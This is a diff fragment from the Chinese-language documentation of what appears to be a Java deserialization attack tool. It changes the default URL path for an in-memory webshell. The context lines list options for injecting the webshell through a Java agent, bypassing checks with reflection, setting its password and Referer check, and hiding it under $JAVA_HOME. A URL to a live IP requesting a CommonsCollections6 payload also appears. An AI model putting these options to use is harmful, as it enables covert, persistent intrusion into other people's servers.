@@ -206,7 +206,7 @@ http://111.229.10.212:3456/setRoute?a=Deserialization/CommonsCollections6/comman
 - o：使用反射绕过
 - w：Windows下使用Agent写入
 - l：Linux下使用Agent写入
-- u：内存马绑定的路径,default [/version.txt]
+- u：内存马绑定的路径,default [/qi4l]
 - pw：内存马的密码,default [p@ssw0rd]
 - r：内存马 Referer check,default [https://nu1r.cn/]
 - h：通过将文件写入$JAVA_HOME来隐藏内存shell，目前只支持 SpringControllerMS
